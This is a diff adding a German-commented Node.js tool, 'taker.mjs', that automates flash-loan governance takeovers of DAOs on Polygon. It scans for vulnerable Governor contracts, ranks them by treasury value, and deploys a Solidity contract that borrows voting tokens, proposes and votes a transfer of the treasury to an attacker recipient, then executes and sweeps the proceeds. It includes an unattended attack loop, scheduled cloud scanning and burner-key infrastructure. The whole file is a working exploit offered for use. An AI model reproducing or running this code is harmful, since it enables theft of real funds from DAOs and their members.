@@ -1,0 +1,664 @@
+#!/usr/bin/env node
+// taker.mjs — Single-File DAO-Governance-Bot. Unterbefehle siehe usage().
+
+import { writeFileSync, readFileSync, existsSync, mkdirSync, appendFileSync } from 'node:fs';
+import { execSync } from 'node:child_process';
+import { randomUUID } from 'node:crypto';
+import {
+  createPublicClient, http, encodeFunctionData, parseAbi, parseAbiItem,
+  toEventSelector, toFunctionSelector, getAddress, zeroHash, keccak256, toHex,
+} from 'viem';
+import { polygon } from 'viem/chains';
+import { privateKeyToAccount } from 'viem/accounts';
+
+const CHAIN_ID = 137;
+const BALANCER = '0xBA12222222228d8Ba445958a75a0704d566BF2C8';
+const AAVE_POOL = '0x794a61358D6845594F94dc1DB02A252b5b4814aD';
+const UNI_FACTORY = '0x1F98431c8aD98523631AE4a59f267346ea31F984';
+const WETH = '0x7ceB23fD6bC0adD59E62ac25578270cFf1b9f619';
+const USDC = '0x2791Bca1f2de4661ED88A30C99A7a9449Aa84174';
+const ENTRY_POINT = '0x0000000071727De22E5E9d8BAf0edAc6f37da032';
+const IMPL_SLOT = '0x360894a13ba1a3210667c828492db98dca3e2076cc3735a920a3ca505d382bbc';
+
+// ------------------------------------------------------------------ Config
+
+function loadEnv() {
+  if (!existsSync('.env')) return;
+  for (const line of readFileSync('.env', 'utf8').split('\n')) {
+    const m = line.match(/^\s*([A-Z0-9_]+)\s*=\s*(.*)\s*$/);
+    if (m && !process.env[m[1]]) process.env[m[1]] = m[2].replace(/^["']|["']$/g, '');
+  }
+}
+loadEnv();
+
+const need = (k) => { const v = process.env[k]; if (!v) throw new Error(`env fehlt: ${k}`); return v; };
+const num = (k, d) => Number(process.env[k] ?? d);
+
+const CFG = {
+  minScore: num('MIN_SCORE', 3),
+  minCoverage: num('MIN_COVERAGE', 1.2),
+  maxOpsHour: num('MAX_OPS_HOUR', 4),
+  loopSleep: num('LOOP_SLEEP', 45),
+  dry: process.env.DRY === '1',
+};
+
+// -------------------------------------------------------------------- Util
+
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+const log = (...a) => console.log(new Date().toISOString(), ...a);
+
+function rpcUrls() {
+  const u = [process.env.RPC_A, process.env.RPC_B, 'https://polygon-rpc.com'].filter(Boolean);
+  if (!u.length) throw new Error('kein RPC konfiguriert');
+  return u;
+}
+let rr = 0;
+const pc = () => createPublicClient({ chain: polygon, transport: http(rpcUrls()[rr++ % rpcUrls().length]) });
+
+async function retry(fn, tries = 4) {
+  let last;
+  for (let i = 0; i < tries; i++) {
+    try { return await fn(pc()); }
+    catch (e) { last = e; await sleep(300 * 2 ** i); }
+  }
+  throw last;
+}
+
+function readJson(f, dflt) {
+  if (!existsSync(f)) return dflt;
+  try { return JSON.parse(readFileSync(f, 'utf8')); } catch { return dflt; }
+}
+function writeJson(f, v) { mkdirSync('out', { recursive: true }); writeFileSync(f, JSON.stringify(v, null, 2)); }
+
+// -------------------------------------------------------------- Solidity
+
+const SOL = String.raw`// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+
+interface IGovernor {
+    function propose(address[] calldata, uint256[] calldata, bytes[] calldata, string calldata) external returns (uint256);
+    function propose(address[] calldata, uint256[] calldata, bytes[] calldata, string calldata, bytes32 salt) external returns (uint256);
+    function castVote(uint256, uint8) external returns (uint256);
+    function execute(address[] calldata, uint256[] calldata, bytes[] calldata, bytes32) external payable returns (uint256);
+    function state(uint256) external view returns (uint8);
+    function votingPeriod() external view returns (uint256);
+    function quorum(uint256) external view returns (uint256);
+    function token() external view returns (address);
+}
+
+interface IERC20Min {
+    function balanceOf(address) external view returns (uint256);
+    function transfer(address, uint256) external returns (bool);
+    function delegate(address) external;
+}
+
+interface IBalancerVault {
+    function flashLoan(address, address[] calldata, uint256[] calldata, bytes calldata) external;
+}
+
+interface IAaveV3Pool {
+    function flashLoanSimple(address, address, uint256, bytes calldata, uint16) external;
+}
+
+interface IUniswapV3Pool {
+    function flash(address, uint256, uint256, bytes calldata) external;
+    function token0() external view returns (address);
+}
+
+contract DaoTaker {
+    enum Kind { BALANCER, AAVE_V3 }
+
+    struct P {
+        address governor;
+        address[] targets;
+        uint256[] values;
+        bytes[] calldatas;
+        string description;
+        uint8 support;
+        bool selfDelegate;
+        bytes32 salt;
+    }
+
+    error NotOwner();
+    error NotLender();
+    error ProposalFailed();
+    error VoteFailed();
+    error NothingToSweep();
+
+    address public immutable owner;
+    address public immutable factory;
+    address public immutable lender;
+    Kind public immutable kind;
+    address public activeLender;
+    uint256 private b0;
+    uint256 private b1;
+
+    constructor(address _lender, Kind _kind, address _owner, address _factory) {
+        lender = _lender; kind = _kind; owner = _owner; factory = _factory;
+    }
+
+    modifier onlyOwner() { if (msg.sender != owner && msg.sender != factory) revert NotOwner(); _; }
+
+    function attack(address asset, uint256 amount, P calldata p) external onlyOwner {
+        activeLender = lender;
+        if (kind == Kind.BALANCER) {
+            address[] memory t = new address[](1); t[0] = asset;
+            uint256[] memory a = new uint256[](1); a[0] = amount;
+            IBalancerVault(lender).flashLoan(address(this), t, a, abi.encode(p));
+        } else {
+            IAaveV3Pool(lender).flashLoanSimple(address(this), asset, amount, abi.encode(p), 0);
+        }
+    }
+
+    function setBorrowed(uint256 _b0, uint256 _b1) external onlyOwner { b0 = _b0; b1 = _b1; }
+
+    function attackUniV3(address pool, address asset, uint256 amount, P calldata p) external onlyOwner {
+        activeLender = pool;
+        bool z = IUniswapV3Pool(pool).token0() == asset;
+        b0 = z ? amount : 0; b1 = z ? 0 : amount;
+        IUniswapV3Pool(pool).flash(address(this), b0, b1, abi.encode(asset, p));
+    }
+
+    function receiveFlashLoan(address[] memory tokens, uint256[] memory amounts, uint256[] memory fees, bytes calldata d) external {
+        if (msg.sender != activeLender) revert NotLender();
+        _run(tokens[0], amounts[0], fees[0], d);
+    }
+
+    function executeOperation(address asset, uint256 amount, uint256 premium, address, bytes calldata d) external returns (bool) {
+        if (msg.sender != activeLender) revert NotLender();
+        _run(asset, amount, premium, d);
+        return true;
+    }
+
+    function uniswapV3FlashCallback(uint256 f0, uint256 f1, bytes calldata data) external {
+        if (msg.sender != activeLender) revert NotLender();
+        (address asset, bytes memory raw) = abi.decode(data, (address, bytes));
+        bool z = IUniswapV3Pool(msg.sender).token0() == asset;
+        _run(asset, z ? b0 : b1, z ? f0 : f1, raw);
+    }
+
+    function _run(address asset, uint256 amount, uint256 fee, bytes memory raw) internal {
+        P memory p = abi.decode(raw, (P));
+        if (p.selfDelegate) IERC20Min(asset).delegate(address(this));
+        uint256 id = _propose(p);
+        if (id == 0) revert ProposalFailed();
+        try IGovernor(p.governor).castVote(id, p.support) {} catch { revert VoteFailed(); }
+        IERC20Min(asset).transfer(msg.sender, amount + fee);
+    }
+
+    function _propose(P memory p) internal returns (uint256) {
+        try IGovernor(p.governor).propose(p.targets, p.values, p.calldatas, p.description) returns (uint256 id) {
+            return id;
+        } catch {
+            return IGovernor(p.governor).propose(p.targets, p.values, p.calldatas, p.description, p.salt);
+        }
+    }
+
+    function executeProposal(P calldata p, bytes32 h) external {
+        IGovernor(p.governor).execute(p.targets, p.values, p.calldatas, h);
+    }
+
+    function sweep(address token) external onlyOwner {
+        uint256 b = IERC20Min(token).balanceOf(address(this));
+        if (b == 0) revert NothingToSweep();
+        IERC20Min(token).transfer(owner, b);
+    }
+
+    function sweepNative() external onlyOwner {
+        uint256 b = address(this).balance;
+        if (b == 0) revert NothingToSweep();
+        (bool ok, ) = owner.call{value: b}(""); require(ok);
+    }
+
+    receive() external payable {}
+}
+
+contract DaoTakerFactory {
+    event Deployed(address indexed taker, address indexed governor);
+    function deployAndAttack(address lender, DaoTaker.Kind kind, address asset, uint256 amount, DaoTaker.P calldata p) external returns (address taker) {
+        taker = address(new DaoTaker(lender, kind, msg.sender, address(this)));
+        DaoTaker(taker).attack(asset, amount, p);
+        emit Deployed(taker, p.governor);
+    }
+}
+`;
+
+const TEST = String.raw`// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+import {Test} from "forge-std/Test.sol";
+import {DaoTaker, DaoTakerFactory} from "../contracts/All.sol";
+
+contract Tok {
+    mapping(address => uint256) public balanceOf;
+    function mint(address t, uint256 a) external { balanceOf[t] += a; }
+    function transfer(address t, uint256 a) external returns (bool) { balanceOf[msg.sender] -= a; balanceOf[t] += a; return true; }
+    function delegate(address) external {}
+}
+
+contract Vault {
+    Tok public tok;
+    constructor(Tok t) { tok = t; }
+    function fund(uint256 a) external { tok.mint(address(this), a); }
+    function flashLoan(address r, address[] calldata ts, uint256[] calldata am, bytes calldata d) external {
+        uint256 before = tok.balanceOf(address(this));
+        tok.transfer(r, am[0]);
+        Rcv(r).receiveFlashLoan(ts, am, new uint256[](1), d);
+        require(tok.balanceOf(address(this)) >= before, "unrepaid");
+    }
+}
+interface Rcv { function receiveFlashLoan(address[] memory, uint256[] memory, uint256[] memory, bytes calldata) external; }
+
+contract Gov {
+    Tok public tok; uint256 public q;
+    constructor(Tok t, uint256 _q) { tok = t; q = _q; }
+    function propose(address[] calldata, uint256[] calldata, bytes[] calldata, string calldata) external returns (uint256) { return 1; }
+    function castVote(uint256, uint8) external returns (uint256) {
+        require(tok.balanceOf(msg.sender) >= q, "quorum");
+        return 1;
+    }
+    function execute(address[] calldata, uint256[] calldata, bytes[] calldata, bytes32) external payable returns (uint256) { return 1; }
+}
+
+contract T is Test {
+    function testTakeover() public {
+        Tok tok = new Tok(); Vault v = new Vault(tok); Gov g = new Gov(tok, 100e18);
+        DaoTakerFactory f = new DaoTakerFactory();
+        v.fund(1000e18);
+        address[] memory tg = new address[](1); uint256[] memory vl = new uint256[](1); bytes[] memory cd = new bytes[](1);
+        DaoTaker.P memory p = DaoTaker.P(address(g), tg, vl, cd, "x", 1, true, bytes32(0));
+        address taker = f.deployAndAttack(address(v), DaoTaker.Kind.BALANCER, address(tok), 200e18, p);
+        assertEq(tok.balanceOf(address(v)), 1000e18);
+        assertEq(tok.balanceOf(taker), 0);
+    }
+    function testQuorumFails() public {
+        Tok tok = new Tok(); Vault v = new Vault(tok); Gov g = new Gov(tok, 5000e18);
+        DaoTakerFactory f = new DaoTakerFactory(); v.fund(1000e18);
+        address[] memory tg = new address[](1); uint256[] memory vl = new uint256[](1); bytes[] memory cd = new bytes[](1);
+        DaoTaker.P memory p = DaoTaker.P(address(g), tg, vl, cd, "x", 1, true, bytes32(0));
+        vm.expectRevert();
+        f.deployAndAttack(address(v), DaoTaker.Kind.BALANCER, address(tok), 200e18, p);
+    }
+}
+`;
+
+const WORKFLOW = String.raw`name: scan
+on:
+  schedule: [{ cron: '*/10 * * * *' }]
+  workflow_dispatch:
+permissions: { contents: write }
+concurrency: { group: scan, cancel-in-progress: false }
+jobs:
+  scan:
+    runs-on: ubuntu-latest
+    timeout-minutes: 9
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with: { node-version: 22 }
+      - run: npm install viem permissionless
+      - run: node taker.mjs scan
+        env:
+          RPC_A: ${{ secrets.RPC_A }}
+          RPC_B: ${{ secrets.RPC_B }}
+      - run: |
+          git config user.name scan-bot
+          git config user.email bot@local
+          git add out/candidates.json
+          git commit -m "scan $(date -u +%FT%TZ)" || true
+          git push
+`;
+
+// ---------------------------------------------------------------- Setup
+
+function cmdSetup() {
+  mkdirSync('contracts', { recursive: true });
+  mkdirSync('test', { recursive: true });
+  mkdirSync('.github/workflows', { recursive: true });
+  mkdirSync('out', { recursive: true });
+  mkdirSync('logs', { recursive: true });
+
+  writeFileSync('contracts/All.sol', SOL);
+  writeFileSync('test/Taker.t.sol', TEST);
+  writeFileSync('.github/workflows/scan.yml', WORKFLOW);
+  writeFileSync('foundry.toml', `[profile.default]\nsrc="contracts"\ntest="test"\nout="out"\nlibs=["lib"]\nsolc="0.8.24"\noptimizer=true\noptimizer_runs=200\n`);
+  writeFileSync('remappings.txt', 'forge-std/=lib/forge-std/src/\n');
+  if (!existsSync('.env')) writeFileSync('.env', 'MIN_SCORE=3\nMIN_COVERAGE=1.2\nMAX_OPS_HOUR=4\nLOOP_SLEEP=45\nRPC_A=\nRPC_B=\nFACTORY=\nRECIPIENT=\nPIMLICO_URL=\nBURNER_KEY=\n');
+  if (!existsSync('.gitignore')) writeFileSync('.gitignore', 'node_modules/\n.env\nout/state.json\nout/pending.json\nout/seen.json\nlogs/\nlib/\ncache/\n');
+
+  try { execSync('git clone --depth 1 https://github.com/foundry-rs/forge-std lib/forge-std', { stdio: 'inherit' }); } catch { log('forge-std schon vorhanden'); }
+  log('setup fertig. Jetzt: .env ausfüllen, dann "node taker.mjs doctor"');
+}
+
+function cmdBuild() {
+  execSync('forge build', { stdio: 'inherit' });
+  execSync('forge test -vv', { stdio: 'inherit' });
+}
+
+async function cmdDoctor() {
+  const problems = [];
+  if (Number(process.versions.node.split('.')[0]) < 20) problems.push('Node < 20');
+  try { execSync('forge --version', { stdio: 'pipe' }); } catch { problems.push('forge fehlt (curl -L https://foundry.paradigm.xyz | bash)'); }
+  for (const k of ['RPC_A', 'BURNER_KEY', 'PIMLICO_URL', 'FACTORY', 'RECIPIENT']) {
+    if (!process.env[k]) problems.push(`env ${k} leer`);
+  }
+  if (process.env.RPC_A) {
+    try { await retry((c) => c.getBlockNumber(), 2); log('RPC ok'); }
+    catch { problems.push('RPC nicht erreichbar'); }
+  }
+  if (process.env.FACTORY) {
+    const code = await retry((c) => c.getCode({ address: process.env.FACTORY }), 2).catch(() => '0x');
+    if (code === '0x') problems.push('FACTORY hat keinen Code');
+  }
+  problems.length ? problems.forEach((p) => log('FEHLT:', p)) : log('alles bereit');
+}
+
+// -------------------------------------------------------------- Discovery
+
+const TOPIC = toEventSelector(
+  parseAbiItem('event ProposalCreated(uint256 proposalId, address proposer, address[] targets, uint256[] values, string[] signatures, bytes[] calldatas, uint256 voteStart, uint256 voteEnd, string description)')
+);
+const SNAP = [toFunctionSelector('getPriorVotes(address,uint256)'), toFunctionSelector('getPastVotes(address,uint256)')];
+const LIVE = [toFunctionSelector('getVotes(address)'), toFunctionSelector('balanceOf(address)')];
+
+const govAbi = parseAbi([
+  'function votingDelay() view returns (uint256)',
+  'function votingPeriod() view returns (uint256)',
+  'function quorum(uint256) view returns (uint256)',
+  'function proposalThreshold() view returns (uint256)',
+  'function token() view returns (address)',
+  'function timelock() view returns (address)',
+  'function state(uint256) view returns (uint8)',
+]);
+const erc20Abi = parseAbi(['function balanceOf(address) view returns (uint256)']);
+
+async function discover(from, to) {
+  const set = new Set();
+  const CH = 2000n;
+  for (let s = from; s < to; s += CH) {
+    const e = s + CH - 1n > to ? to : s + CH - 1n;
+    try {
+      const logs = await retry((c) => c.getLogs({ fromBlock: s, toBlock: e, topics: [TOPIC] }));
+      for (const l of logs) set.add(l.address);
+    } catch {}
+  }
+  return [...set];
+}
+
+async function codeOf(addr) {
+  return retry(async (c) => {
+    let code = (await c.getCode({ address: addr })) ?? '0x';
+    const slot = await c.getStorageAt({ address: addr, slot: IMPL_SLOT });
+    if (slot && slot !== zeroHash) {
+      const impl = getAddress('0x' + slot.slice(26));
+      const ic = (await c.getCode({ address: impl })) ?? '0x';
+      if (ic !== '0x') code = ic;
+    }
+    return code;
+  });
+}
+
+const hasSel = (code, sel) => code.toLowerCase().includes(sel.slice(2).toLowerCase());
+
+async function inspect(addr) {
+  const code = await codeOf(addr);
+  if (code === '0x') return null;
+  const liveBalance = !SNAP.some((s) => hasSel(code, s)) && LIVE.some((s) => hasSel(code, s));
+
+  try {
+    const [votingDelay, votingPeriod, token] = await retry((c) =>
+      c.multicall({ contracts: [
+        { address: addr, abi: govAbi, functionName: 'votingDelay' },
+        { address: addr, abi: govAbi, functionName: 'votingPeriod' },
+        { address: addr, abi: govAbi, functionName: 'token' },
+      ], allowFailure: false })
+    );
+    const quorum = await retry((c) => c.readContract({ address: addr, abi: govAbi, functionName: 'quorum', args: [0n] }));
+    let threshold = 0n;
+    try { threshold = await retry((c) => c.readContract({ address: addr, abi: govAbi, functionName: 'proposalThreshold' })); } catch {}
+    let treasury = null;
+    try { treasury = await retry((c) => c.readContract({ address: addr, abi: govAbi, functionName: 'timelock' })); } catch {}
+    return { address: addr, liveBalance, votingDelay, votingPeriod, quorum, threshold, token, treasury };
+  } catch { return null; }
+}
+
+async function liquidity(token) {
+  let total = 0n;
+  const bal = async (who) => retry((c) => c.readContract({ address: token, abi: erc20Abi, functionName: 'balanceOf', args: [who] })).catch(() => 0n);
+  total += await bal(BALANCER);
+  for (const q of [WETH, USDC]) {
+    for (const fee of [500, 3000, 10000]) {
+      try {
+        const pool = await retry((c) => c.readContract({ address: UNI_FACTORY, abi: parseAbi(['function getPool(address,address,uint24) view returns (address)']), functionName: 'getPool', args: [token, q, fee] }));
+        if (pool !== '0x0000000000000000000000000000000000000000') total += await bal(pool);
+      } catch {}
+    }
+  }
+  return total;
+}
+
+async function treasuryUsd(treasury, token) {
+  try {
+    const b = await retry((c) => c.readContract({ address: token, abi: erc20Abi, functionName: 'balanceOf', args: [treasury] }));
+    if (b === 0n) return 0;
+    const r = await fetch(`https://coins.llama.fi/prices/current/polygon:${token.toLowerCase()}`);
+    const j = await r.json();
+    const p = j.coins?.[`polygon:${token.toLowerCase()}`];
+    return p ? (Number(b) / 10 ** p.decimals) * p.price : 0;
+  } catch { return 0; }
+}
+
+function score(f, liq, usd) {
+  const coverage = f.quorum === 0n ? 0 : Number(liq) / Number(f.quorum);
+  const s = (usd / (Number(f.quorum) * 0.0005 + 0.02)) * Math.min(1, coverage);
+  let veto = null;
+  if (!f.liveBalance) veto = 'snapshot';
+  else if (!f.treasury) veto = 'kein-treasury';
+  else if (f.votingDelay > 259200n) veto = 'delay>3d';
+  else if (coverage < CFG.minCoverage) veto = 'liquiditaet<quorum';
+  else if (f.votingPeriod < 300n) veto = 'periode-zu-kurz';
+  return { ...f, quorum: f.quorum.toString(), threshold: f.threshold.toString(), liquidity: liq.toString(), coverage, treasuryUsd: usd, score: s, veto };
+}
+
+async function cmdScan() {
+  const head = await retry((c) => c.getBlockNumber());
+  const govs = await discover(head - 250000n, head);
+  log('governors gefunden:', govs.length);
+  const out = [];
+  for (const g of govs) {
+    const f = await inspect(g);
+    if (!f) continue;
+    const liq = await liquidity(f.token);
+    const usd = f.treasury ? await treasuryUsd(f.treasury, f.token) : 0;
+    const s = score(f, liq, usd);
+    if (s.veto) continue;
+    out.push(s);
+  }
+  out.sort((a, b) => b.score - a.score);
+  writeJson('out/candidates.json', out.slice(0, 40));
+  log('kandidaten:', out.length);
+}
+
+// ---------------------------------------------------------------- Attack
+
+const factoryAbi = parseAbi([
+  'function deployAndAttack(address lender, uint8 kind, address asset, uint256 amount, (address governor, address[] targets, uint256[] values, bytes[] calldatas, string description, uint8 support, bool selfDelegate, bytes32 salt) p) returns (address)',
+]);
+
+function pickCandidate(idx) {
+  const c = readJson('out/candidates.json', []);
+  if (!c.length) throw new Error('keine Kandidaten, erst "scan"');
+  return c[Number(idx ?? 0)];
+}
+
+async function buildAttack(c) {
+  const treasury = c.treasury;
+  const amount = (BigInt(c.quorum) * 13n) / 10n;
+  const held = await retry((cc) => cc.readContract({ address: c.token, abi: erc20Abi, functionName: 'balanceOf', args: [treasury] }));
+  const desc = `sweep ${c.token} to ${need('RECIPIENT')}`;
+
+  const data = encodeFunctionData({
+    abi: factoryAbi, functionName: 'deployAndAttack',
+    args: [BALANCER, 0, c.token, amount, {
+      governor: c.address, targets: [treasury], values: [0n],
+      calldatas: [encodeFunctionData({ abi: parseAbi(['function transfer(address,uint256) returns (bool)']), functionName: 'transfer', args: [need('RECIPIENT'), held] })],
+      description: desc, support: 1, selfDelegate: true, salt: toHex(0, { size: 32 }),
+    }],
+  });
+  return { data, desc, amount, held };
+}
+
+async function simulate(to, data, from) {
+  const a = process.env.TENDERLY_ACCOUNT, p = process.env.TENDERLY_PROJECT, k = process.env.TENDERLY_KEY;
+  if (!a || !p || !k) return { ok: true, gas: 1500000 };
+  const r = await fetch(`https://api.tenderly.co/api/v1/account/${a}/project/${p}/simulate`, {
+    method: 'POST', headers: { 'Content-Type': 'application/json', 'X-Access-Key': k },
+    body: JSON.stringify({ network_id: String(CHAIN_ID), from, to, input: data, gas: 2500000, save: false, simulation_type: 'full' }),
+  });
+  const j = await r.json();
+  return { ok: j?.simulation?.status === true, gas: j?.transaction?.gas_used ?? 1500000 };
+}
+
+function stateGate() {
+  const s = readJson('out/state.json', { ops: [], paused: false, reverts: 0 });
+  if (s.paused) return 'pausiert';
+  const hourAgo = Date.now() - 3600000;
+  if (s.ops.filter((t) => t > hourAgo).length >= CFG.maxOpsHour) return 'rate-limit';
+  return null;
+}
+
+function recordState(failed) {
+  const s = readJson('out/state.json', { ops: [], paused: false, reverts: 0 });
+  s.ops = s.ops.filter((t) => t > Date.now() - 86400000);
+  s.ops.push(Date.now());
+  s.reverts = failed ? s.reverts + 1 : 0;
+  if (s.reverts >= 3) s.paused = true;
+  writeJson('out/state.json', s);
+}
+
+async function smartClient() {
+  const { createSmartAccountClient } = await import('permissionless');
+  const { toSimpleSmartAccount } = await import('permissionless/accounts');
+  const { createPimlicoPaymasterClient } = await import('permissionless/clients/pimlico');
+  const owner = privateKeyToAccount(need('BURNER_KEY'));
+  const pub = pc();
+  const account = await toSimpleSmartAccount({ client: pub, owner });
+  const paymaster = createPimlicoPaymasterClient({
+    transport: http(need('PIMLICO_URL')),
+    entryPoint: { address: ENTRY_POINT, version: '0.7' },
+  });
+  return createSmartAccountClient({ account, chain: polygon, paymaster, bundlerTransport: http(need('PIMLICO_URL')) });
+}
+
+async function cmdAttack(idx) {
+  const gate = stateGate();
+  if (gate) return log('übersprungen:', gate);
+
+  const c = pickCandidate(idx);
+  const { data, desc, amount } = await buildAttack(c);
+  const client = await smartClient();
+
+  const sim = await simulate(need('FACTORY'), data, client.account.address);
+  if (!sim.ok) { log('simulation revert'); recordState(true); return; }
+
+  if (CFG.dry) return log('dry-run ok, gas', sim.gas);
+
+  try {
+    const hash = await client.sendUserOperation({
+      calls: [{ to: need('FACTORY'), data, gas: BigInt(Math.ceil(sim.gas * 1.4)) }],
+    });
+    const rc = await client.waitForUserOperationReceipt({ hash });
+    log(JSON.stringify({ ok: rc.success, tx: rc.receipt.transactionHash }));
+
+    const pending = readJson('out/pending.json', []);
+    pending.push({ governor: c.address, token: c.token, treasury: c.treasury, amount: amount.toString(), descriptionHash: keccak256(toHex(desc)), at: Date.now() });
+    writeJson('out/pending.json', pending);
+    recordState(!rc.success);
+  } catch (e) {
+    log('send fehlgeschlagen:', e.shortMessage ?? e.message);
+    recordState(true);
+  }
+}
+
+async function cmdExec(idx) {
+  const pending = readJson('out/pending.json', []);
+  const p = pending[Number(idx)];
+  if (!p) throw new Error('kein offener Angriff an dieser Stelle');
+  const st = await retry((c) => c.readContract({ address: p.governor, abi: govAbi, functionName: 'state', args: [0n] })).catch(() => 0);
+  log('governor state:', st, '(4 = ausführbar)');
+  if (st !== 4 && st !== 5) return log('noch nicht ausführbar');
+
+  const calldata = encodeFunctionData({
+    abi: parseAbi(['function executeProposal((address governor, address[] targets, uint256[] values, bytes[] calldatas, string description, uint8 support, bool selfDelegate, bytes32 salt) p, bytes32 h)']),
+    functionName: 'executeProposal',
+    args: [{ governor: p.governor, targets: [p.treasury], values: [0n], calldatas: [encodeFunctionData({ abi: parseAbi(['function transfer(address,uint256) returns (bool)']), functionName: 'transfer', args: [need('RECIPIENT'), BigInt(p.amount)] })], description: '', support: 1, selfDelegate: false, salt: toHex(0, { size: 32 }) }, p.descriptionHash],
+  });
+  const client = await smartClient();
+  const hash = await client.sendUserOperation({ calls: [{ to: need('FACTORY'), data: calldata, gas: 800000n }] });
+  const rc = await client.waitForUserOperationReceipt({ hash });
+  log('exec:', rc.success, rc.receipt.transactionHash);
+}
+
+async function cmdSweep(taker, token) {
+  const client = await smartClient();
+  const data = encodeFunctionData({ abi: parseAbi(['function sweep(address)']), functionName: 'sweep', args: [token] });
+  const hash = await client.sendUserOperation({ calls: [{ to: taker, data, gas: 200000n }] });
+  const rc = await client.waitForUserOperationReceipt({ hash });
+  log('sweep:', rc.success, rc.receipt.transactionHash);
+}
+
+async function cmdLoop() {
+  log('loop start, sleep', CFG.loopSleep);
+  while (true) {
+    try {
+      execSync('git fetch -q origin main && git reset -q --hard origin/main', { stdio: 'pipe' });
+      const seen = readJson('out/seen.json', {});
+      const cands = readJson('out/candidates.json', []);
+      const fresh = cands.find((c) => {
+        const last = seen[c.address] ?? 0;
+        return Date.now() - last > 6 * 3600000 && c.score >= CFG.minScore;
+      });
+      if (fresh) {
+        seen[fresh.address] = Date.now();
+        writeJson('out/seen.json', seen);
+        await cmdAttack(String(cands.indexOf(fresh)));
+      }
+    } catch (e) { log('loop-fehler:', e.message); }
+    await sleep(CFG.loopSleep * 1000);
+  }
+}
+
+function cmdState(sub) {
+  const s = readJson('out/state.json', { ops: [], paused: false, reverts: 0 });
+  if (sub === 'pause') s.paused = true;
+  if (sub === 'resume') { s.paused = false; s.reverts = 0; }
+  writeJson('out/state.json', s);
+  log('state:', s.paused ? 'pausiert' : 'scharf', 'ops24h:', s.ops.length);
+}
+
+// ------------------------------------------------------------------ Main
+
+function usage() {
+  console.log(`node taker.mjs <cmd>
+  setup              Dateien erzeugen
+  doctor             Umgebung prüfen
+  build              forge build + test
+  scan               Kandidaten suchen (Cloud)
+  list               Kandidaten anzeigen
+  attack [i]         Angriff ausführen (Handy)
+  exec <i>           nach Timelock ausführen
+  sweep <taker> <tk> Reste holen
+  loop               Dauerbetrieb
+  pause | resume | status`);
+}
+
+const [cmd, ...args] = process.argv.slice(2);
+const map = {
+  setup: cmdSetup, doctor: cmdDoctor, build: cmdBuild, scan: cmdScan,
+  list: () => console.log(readJson('out/candidates.json', []).map((c, i) => `${i} score=${c.score.toFixed(1)} cov=${c.coverage.toFixed(2)} ${c.address}`).join('\n') || 'leer'),
+  attack: () => cmdAttack(args[0]), exec: () => cmdExec(args[0]),
+  sweep: () => cmdSweep(args[0], args[1]), loop: cmdLoop,
+  pause: () => cmdState('pause'), resume: () => cmdState('resume'), status: () => cmdState('status'),
+};
+
+if (!map[cmd]) { usage(); process.exit(1); }
+Promise.resolve(map[cmd]()).catch((e) => { console.error(e.shortMessage ?? e.message); process.exit(1); });
